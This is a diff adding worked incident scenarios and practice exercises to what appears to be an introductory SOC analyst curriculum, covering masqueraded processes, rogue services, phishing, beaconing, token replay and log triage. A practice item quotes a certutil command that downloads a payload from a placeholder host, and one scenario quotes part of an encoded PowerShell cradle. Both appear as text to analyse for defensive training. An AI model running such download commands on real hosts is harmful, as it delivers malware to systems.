@@ -53,6 +53,19 @@ export const M0_LESSONS: TrackLesson[] = [
       'Services run with nobody logged in. An attacker hiding inside a service survives reboots and works nights — background persistence is the classic foothold.',
       'Near-miss filenames (scvhost for svchost, chr0me for chrome) are the oldest trick in the book and still work. Read names character by character.',
     ],
+    worked: {
+      scenario: 'A help-desk analyst reports WKSTN-FIN-04 feels sluggish at 10:15 UTC and is about to reboot it before opening a ticket. EDR shows PID 4172 (`scvhost.exe`) consuming 92% CPU from `C:\\Users\\mchen\\AppData\\Local\\Temp`.',
+      steps: [
+        { action: 'Stop the reboot', detail: 'RAM holds volatile process memory, decrypted strings, and live sockets — rebooting erases that picture permanently.' },
+        { action: 'Check image path and parent', detail: 'Real `svchost.exe` lives in `C:\\Windows\\System32` spawned by `services.exe` as SYSTEM. `scvhost.exe` under `Temp` spawned by `explorer.exe` is masquerading.' },
+        { action: 'Capture state before containment', detail: 'Record PID, full path, SHA-256 hash, open network connections, and parent PID; then isolate rather than power off.' },
+      ],
+      verdict: 'Escalate as suspected masqueraded binary execution (T1036.005). Keep the host powered on and network-isolated so volatile evidence survives for L2 acquisition.',
+    },
+    practice: {
+      guided: 'Open Task Manager (Windows) or `ps aux` (Linux) on a lab machine, pick three running processes, and write down Name, PID, Parent, Owner, and Full Path.',
+      challenge: 'You see `lsass.exe` running from `C:\\ProgramData\\lsass.exe` at 02:30 UTC. Name two immediate checks and state why you must not reboot first.',
+    },
     takeaway: 'A computer is a CPU executing instructions, RAM holding the live working copy, storage remembering everything, and processes — including invisible background services — doing the work. Every security story you will ever read is a story about one of those parts being misused. When telemetry says "process 4172 did something", you now know what a process is, why its parent matters, and why the file on disk is only half the story.',
   },
   // ----------------------------------------------------------
@@ -94,6 +107,19 @@ export const M0_LESSONS: TrackLesson[] = [
       'Services and scheduled tasks are reboot-proof persistence. New ones appearing on a machine are high-value investigation starting points.',
       'Linux /tmp and Windows Temp are the same concept: world-writable scratch. Malware loves landing there precisely because no one audits scratch.',
     ],
+    worked: {
+      scenario: 'System log shows Event ID 7045 registering service `Windows Update Helper` with `ImagePath: C:\\Users\\Public\\wupdate_svc.exe` set to `auto start` as `LocalSystem` at 03:14 UTC.',
+      steps: [
+        { action: 'Distrust the display name', detail: 'Anyone with admin privilege can name a service `Windows Update Helper`. Inspect `ImagePath` and signer first.' },
+        { action: 'Read the privilege & start type', detail: '`auto start` ensures reboot persistence; `LocalSystem` gives unrestricted control over the entire OS.' },
+        { action: 'Correlate the channel', detail: 'Check System 7045 alongside Security 4697 (if enabled), 4624 logons, and file creation time for `wupdate_svc.exe`.' },
+      ],
+      verdict: 'True-positive persistence indicator (T1543.003). Quarantine/isolate, collect the binary hash, and investigate how the actor obtained admin rights to install a service.',
+    },
+    practice: {
+      guided: 'Compare Windows System Event 7045 vs Security Event 4697 and list the exact directory where legitimate OS binaries normally reside.',
+      challenge: 'A developer claims a new scheduled task pointing to `C:\\Users\\Public\\sync.ps1` is benign. List three pieces of evidence that would confirm or refute that claim.',
+    },
     takeaway: 'The OS shares the hardware, manages files and permissions, tracks user identities with authority levels, and writes the logs you will live in. Files live in trees you can read; users sit on a privilege ladder whose top rung owns the machine; services and scheduled tasks keep work alive with nobody watching — which is exactly what an attacker wants too. Every Windows event you will ever read is the OS reporting on one of these mechanisms doing its job or being abused.',
   },
   // ----------------------------------------------------------
@@ -139,6 +165,19 @@ export const M0_LESSONS: TrackLesson[] = [
       'Beaconing is rhythm: same destination, regular intervals, small payloads. Regularity is the tell — humans are messy, machines tick.',
       'Read requests top to bottom: method, path, status, headers. Every web attack investigation is this skill at speed.',
     ],
+    worked: {
+      scenario: 'A user clicks an invoice link with a green browser padlock (`https://login-m365-secure.example/auth`). Endpoint DNS logs show the domain resolved 11 seconds before a risky sign-in alert fired.',
+      steps: [
+        { action: 'Separate encryption from trust', detail: 'Valid TLS certificates are free and automated — the padlock only proves traffic is encrypted to *whoever* registered that domain.' },
+        { action: 'Inspect DNS & domain age', detail: 'Passive DNS and WHOIS show the look-alike domain is 4 days old — far younger than any legitimate Microsoft portal.' },
+        { action: 'Pivot past the click', detail: 'DNS and proxy logs prove navigation, not credential entry; inspect Entra ID `SigninLogs` for follow-on auth from a new ASN.' },
+      ],
+      verdict: 'Confirmed phishing lure navigation (T1566.002). Check whether credentials or session tokens were captured and block the domain across both IPv4 and IPv6 controls.',
+    },
+    practice: {
+      guided: 'Trace the five steps of loading `https://example.org` (DNS → TCP/QUIC → TLS → HTTP GET → render) and note which log source sees each step.',
+      challenge: 'If a workstation uses DNS-over-HTTPS (DoH), explain why a perimeter port-53 tap returns zero hits and which telemetry source replaces it.',
+    },
     takeaway: 'The web is a five-step conversation — resolve the name, connect, request, respond, render — and every web-borne attack is an abuse of one of those steps. DNS translates names to addresses and leaves a diary behind; HTTPS encrypts content but not the existence of conversations; the padlock proves encryption, not honesty. Normal traffic has a human rhythm; malware traffic has machine rhythm. You will spend this course learning to hear the difference.',
   },
   // ----------------------------------------------------------
@@ -180,6 +219,19 @@ export const M0_LESSONS: TrackLesson[] = [
       'Bursts are humans, ticks are malware. Regular intervals to one unfamiliar destination is the classic beaconing shape.',
       'Port 3389 (RDP) exposed to the Internet is an open wound — no legitimate small network does this, and every attacker scanner checks for it daily.',
     ],
+    worked: {
+      scenario: 'A workstation (`10.10.14.22`) shows an ESTABLISHED flow to `198.51.100.77:443` repeating every 60s (±2s) for 2 hours, plus three sequential `SYN_SENT` connections to peer workstations on port `445` at 02:14 UTC.',
+      steps: [
+        { action: 'Identify the initiator', detail: 'High ephemeral source port (`52341`) targeting `443` marks `10.10.14.22` as the outbound client.' },
+        { action: 'Read the shape over time', detail: '140 evenly spaced 60s connections overnight match machine-driven C2 beaconing, not bursty human browsing.' },
+        { action: 'Interpret peer SMB attempts', detail: 'Workstation-to-workstation port `445` probes outside admin hosts or change windows indicate internal lateral discovery.' },
+      ],
+      verdict: 'High-confidence C2 beacon plus lateral SMB reconnaissance. Pivot to the owning process on `10.10.14.22` and check target hosts for Event 4624 Type 3 / 4625.',
+    },
+    practice: {
+      guided: 'From a sample netstat table, label each connection as client-initiated or server-listening using source vs destination port numbers.',
+      challenge: 'Explain why a core router firewall log shows zero records of a file transfer between two workstations sharing the same VLAN.',
+    },
     takeaway: 'IP addresses name machines; ports name programs; protocols are the agreed languages between them. Switches wire the local network, routers bridge networks and rewrite addresses on the way. A connection table reads like a diary — protocol, local, remote, state — and its two most important shapes are scans (one source, many targets, mapping) and beacons (one source, one target, ticking). You now hold the vocabulary every later module builds evidence with.',
   },
   // ----------------------------------------------------------
@@ -217,6 +269,19 @@ export const M0_LESSONS: TrackLesson[] = [
       'Groups are how authority moves. Membership changes in privileged groups are among the highest-signal events in the entire SOC queue.',
       'Failure patterns are evidence: one is a typo, hundreds are a spray. Always ask for the pattern, not the single line.',
     ],
+    worked: {
+      scenario: 'Entra ID logs a successful MFA sign-in for `mchen@corp.example` from her compliant Windows laptop at 08:11 UTC, then a second valid session for the same user from an unmanaged Linux host (`203.0.113.99`) at 08:13 UTC.',
+      steps: [
+        { action: 'Recognize session replay', detail: 'Two valid sessions with mismatched OS, compliance state, and ASN within 165 seconds indicate stolen cookie/token replay (AiTM).' },
+        { action: 'Apply the right containment order', detail: 'Password reset alone leaves stolen tokens active — REVOKE active sessions and refresh tokens FIRST, then reset password.' },
+        { action: 'Audit post-access persistence', detail: 'Check `AuditLogs` for newly registered MFA methods or OAuth app consents, and `Purview Audit` for mailbox forwarding rules.' },
+      ],
+      verdict: 'Confirmed account takeover via session-token replay (T1550.004). Execute revocation-before-reset, inspect MFA methods, and notify the user out-of-band.',
+    },
+    practice: {
+      guided: 'Write down one concrete example where authentication succeeds but authorization correctly denies access (403 / Access Denied).',
+      challenge: 'A colleague resets the password of a phished user and closes the ticket. Explain the exact security gap left open and how to close it.',
+    },
     takeaway: 'Authentication proves who; authorization decides what; accounting records what happened. Passwords establish identity, MFA hardens it, and the session token that follows is a key attackers would rather steal than earn. Least privilege caps blast radius, groups move authority, and a successful sign-in is a claim requiring corroboration — not a conclusion. These distinctions are the load-bearing walls of every identity investigation you will ever run.',
   },
   // ----------------------------------------------------------
@@ -258,6 +323,19 @@ export const M0_LESSONS: TrackLesson[] = [
       'Practice in the lab, not on production. rm and format are instant and unforgiving — there is no undo on the command line.',
       'Learn the output of tasklist, netstat and ps on a healthy machine first. You cannot spot abnormal until you know the sound of normal.',
     ],
+    worked: {
+      scenario: 'Defender XDR alerts on `powershell.exe -NoP -W Hidden -enc SQBFAFgA...` spawned by `explorer.exe` immediately after the user visited a fake browser CAPTCHA page.',
+      steps: [
+        { action: 'Never execute on a live host', detail: 'Treat every unknown command line as hostile text — decode offline using safe UTF-16LE Base64 decoding.' },
+        { action: 'Read switches left to right', detail: '`-NoP` skips profiles, `-W Hidden` conceals the window, and `-enc` hides the payload from casual glances.' },
+        { action: 'Verify execution outcome', detail: 'Check `PowerShell/Operational` Event ID 4104 (de-obfuscated script block), DNS/proxy requests, and child process writes.' },
+      ],
+      verdict: 'Suspected ClickFix interactive paste-and-run cradle (T1204.004). Isolate the workstation, decode the payload offline, and block the staging URL.',
+    },
+    practice: {
+      guided: 'Explain in plain English what `Get-Process`, `grep -i failed`, and `sort | uniq -c | sort -rn` do without modifying system state.',
+      challenge: 'Read `certutil -urlcache -f http://x.example/stage.exe C:\\Users\\Public\\s.exe` aloud as a verb-object sentence and name the next two logs to inspect.',
+    },
     takeaway: 'The command line scales: one typed line becomes fleet-wide automation — for defenders and attackers equally. Navigation, inspection and connection commands are your new native tongue; scripts make commands travel; encoded commands hide intent until decoded. Every line you will ever see in telemetry is a sentence you can learn to read. Practice in the lab, treat every command as consequential, and the terminal stops being intimidating and becomes the most honest instrument in the building.',
   },
   // ----------------------------------------------------------
@@ -295,6 +373,19 @@ export const M0_LESSONS: TrackLesson[] = [
       'State evidence, inference and unknowns as three separate things. That sentence structure is the profession.',
       'Unusual ≠ malicious, and normal-looking ≠ safe. The job is explaining the anomaly, not reacting to it.',
     ],
+    worked: {
+      scenario: 'An alert notes a user clicked a link in an external email. Five minutes later, Entra ID shows a valid login from an unusual IP. A teammate asks to close it as "user hacked."',
+      steps: [
+        { action: 'Separate Observed vs Inferred', detail: 'Observed: mail link click + unusual-IP sign-in. Inferred: probable AiTM credential/session theft.' },
+        { action: 'State Unknowns explicitly', detail: 'Unknown: whether any inbox rule was created, whether files were downloaded, or whether the user was traveling.' },
+        { action: 'Recommend layered controls', detail: 'Pair phishing-resistant MFA (FIDO2), conditional access, session revocation, and user verification out-of-band.' },
+      ],
+      verdict: 'Write the ticket in three clean blocks — OBSERVED, INFERRED, UNKNOWN — so L2 can immediately confirm or falsify the compromise without repeating work.',
+    },
+    practice: {
+      guided: 'Rewrite "The laptop got ransomware from an email" into separate Observed, Inferred, and Unknown lines.',
+      challenge: 'Match patching, phishing-resistant MFA, and immutable tested backups to the exact attack class each control mitigates best.',
+    },
     takeaway: 'Threats exploit vulnerabilities; controls intervene; risk is the conversation about how much of each to accept. The defender mindset — assume breach, verify claims, evidence before verdicts — is a set of habits you build now, not a title you earn later. And the calibration discipline (unusual is a question, not an answer) is what the entire rest of this course trains, module by module, artifact by artifact.',
   },
   // ----------------------------------------------------------
@@ -332,6 +423,19 @@ export const M0_LESSONS: TrackLesson[] = [
       'A false positive is evidence the detection needs tuning, not garbage. FP analysis is how detection quality improves.',
       'Timestamps anchor everything. Before comparing two records, confirm they are in the same timezone — half of all "impossible" timing is clock skew.',
     ],
+    worked: {
+      scenario: 'A raw JSON SecurityEvent arrives: `EventID: 4625`, `TargetUserName: svc_backup`, `IpAddress: 10.10.22.19`, `LogonType: 3`, `SubStatus: 0xC000006A`.',
+      steps: [
+        { action: 'Bucket into 5W', detail: 'When (UTC), Who (`svc_backup` from `10.10.22.19`), What (`4625` failed network logon), Outcome (wrong password `0xC000006A`), Where (`WKSTN-HR-07`).' },
+        { action: 'Distinguish Event vs Alert vs Incident', detail: 'One 4625 is a raw event; 80 in a minute becomes an alert; confirmed unauthorized password spraying becomes an incident.' },
+        { action: 'Check benign explanations first', detail: 'Verify password-rotation tickets and scheduled jobs before paging IR — IOCs (`10.10.22.19`) age fast, TTPs (`T1110.003`) endure.' },
+      ],
+      verdict: 'Single event alone is insufficient to declare a breach — pivot across time and target count for `10.10.22.19` and confirm against change records.',
+    },
+    practice: {
+      guided: 'Take any single line from a SIEM table and map every field to When, Who, What, Outcome, and Where.',
+      challenge: 'Explain why closing a false positive with just "FP — benign" hurts next week\'s SOC shift, and write a two-sentence tuning note instead.',
+    },
     takeaway: 'Logs are the diary systems write about themselves, and investigations are the art of interrogating that diary. Events become alerts when detections claim relevance; alerts become your work when you classify them against evidence; true positives become incidents when they warrant response. IOCs are artifacts (fast, perishable), TTPs are behaviors (slow, durable), and the analyst is the judgment layer between pattern-matching and truth. Everything else in this course equips that judgment.',
   },
 ]
